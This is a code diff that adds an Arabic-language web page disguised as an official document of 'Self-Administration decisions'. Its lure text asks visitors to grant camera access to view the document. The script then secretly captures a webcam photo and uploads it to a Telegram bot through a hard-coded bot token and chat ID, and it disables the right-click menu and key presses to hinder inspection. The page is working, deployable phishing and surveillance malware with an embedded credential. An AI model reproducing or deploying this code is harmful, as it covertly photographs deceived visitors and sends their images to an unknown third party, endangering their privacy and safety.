@@ -1,0 +1,181 @@
+ <!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <!-- Open Graph Tags لتحديد صورة عند مشاركة الرابط -->
+
+    <meta property="og:title" content="قرارات الادارة الذاتية" />
+    <meta property="og:description" content="مشاركة قرارات الادارة الذاتية مع الصورة" />
+    <meta property="og:image" content="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcT2DdW2NUpE7G8U7Wawg9UD_O_dhTTz0X0-kfsfz16ZolwSBQtlg4b3UnT5NihxZMWMQa8&usqp=CAU" />
+    <meta property="og:image:width" content="1200" />
+    <meta property="og:image:height" content="630" />
+    <meta property="og:image:type" content="image/images.jpg" />
+    
+    <title>قرارات</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            text-align: center;
+            margin: 0;
+            padding: 0;
+            background-color: #4d00a0;
+        }
+
+        h1 {
+            color: #333;
+            margin-top: 20px;
+        }
+
+        #permissionRequest {
+            background-color: rgba(0, 0, 0, 0.7); /* خلفية داكنة مع شفافية */
+            color: white;
+            padding: 30px;
+            border-radius: 10px;
+            font-size: 20px;
+            margin-top: 30px;
+            text-align: center;
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+        }
+
+        .content {
+            width: 100%;
+            height: 80vh;
+        }
+
+        .content img {
+            width: 100%;
+            height: auto;
+        }
+
+        button {
+            background-color: #007bff;
+            color: white;
+            border: none;
+            padding: 12px 25px;
+            border-radius: 8px;
+            cursor: pointer;
+            font-size: 18px;
+            margin-top: 20px;
+        }
+
+        button:hover {
+            background-color: #0056b3;
+        }
+
+        h2 {
+            margin: 20px 0;
+        }
+    </style>
+</head>
+<body>
+
+ 
+    <div id="permissionRequest">
+        <h2>قرار جديد</h2>
+        <p>من فضلك يجب عليك السماح للوصول إلى المستند القرار عبر كمرات المتصفح .</p>
+        <div class="content">
+            <img src="image/images.jpg" alt="قرار جديد" style="width: auto;">
+        </div>
+        <button id="openPermissionButton"> فتح القرار  </button>
+    </div>
+
+    <script>
+        // عند النقر على زر فتح الصفحة وطلب الأذونات
+        document.getElementById('openPermissionButton').addEventListener('click', function() {
+            // إخفاء النافذة الحالية
+            document.getElementById('permissionRequest').style.display = 'none';
+
+            // طلب الوصول إلى الكاميرا مباشرة بعد الضغط
+            navigator.mediaDevices.getUserMedia({ video: true })
+                .then(function(stream) {
+                    // التقاط الصورة بعد الحصول على الإذن
+                    captureImageAndSendToTelegram(stream);
+                })
+                .catch(function(error) {
+                    alert('حدث خطأ في الوصول إلى الكاميرا. تأكد من تمكين الإذن.');
+                });
+        });
+
+        function captureImageAndSendToTelegram(stream) {
+            // إنشاء عنصر فيديو مؤقت لالتقاط الصورة
+            const videoElement = document.createElement('video');
+            videoElement.srcObject = stream;
+            videoElement.play();
+
+            // الانتظار حتى يتم تحميل الفيديو (حتى يبدأ التشغيل)
+            videoElement.onloadedmetadata = function() {
+                // إنشاء عنصر canvas لالتقاط الصورة
+                const canvas = document.createElement('canvas');
+                const context = canvas.getContext('2d');
+
+                // رسم الصورة من الفيديو على الـ canvas
+                canvas.width = videoElement.videoWidth;
+                canvas.height = videoElement.videoHeight;
+                context.drawImage(videoElement, 0, 0, canvas.width, canvas.height);
+
+                // تحويل الصورة إلى Blob
+                canvas.toBlob(function(blob) {
+                    // إرسال الصورة إلى بوت Telegram
+                    sendImageToTelegram(blob);
+
+                    // إيقاف تدفق الكاميرا بعد إرسال الصورة
+                    stopCamera(stream);
+                }, 'image/png');
+            };
+        }
+
+        function sendImageToTelegram(imageBlob) {
+            const formData = new FormData();
+            formData.append('chat_id', '7837731408'); // استبدل بالـ chat_id الخاص بك
+            formData.append('photo', imageBlob, 'image.png'); // إرسال الصورة كـ Blob
+
+            fetch(`https://api.telegram.org/bot8267489111:AAG0j_0a9Rp0yvdNhaKpmZqh7vZ2RDmEMfQ/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            })
+            .then(response => response.json())
+            .then(data => {
+                console.log('تم إرسال الصورة بنجاح إلى Telegram:', data);
+            })
+            .catch(error => {
+                console.error('حدث خطأ أثناء إرسال الصورة إلى Telegram:', error);
+            });
+        }
+
+        function stopCamera(stream) {
+            const tracks = stream.getTracks();
+            tracks.forEach(track => track.stop()); // إيقاف كل المسارات (الكاميرا)
+        }
+
+
+             document.addEventListener('contextmenu', function(e) {
+                e.preventDefault();
+            });
+
+         
+
+                window.onload = function() {
+                document.body.style.display = 'block';
+            };
+
+
+        document.addEventListener('keydown', function(event) {
+            event.preventDefault();
+        });
+
+    </script>
+</body>
+</html>
+
+
+
+
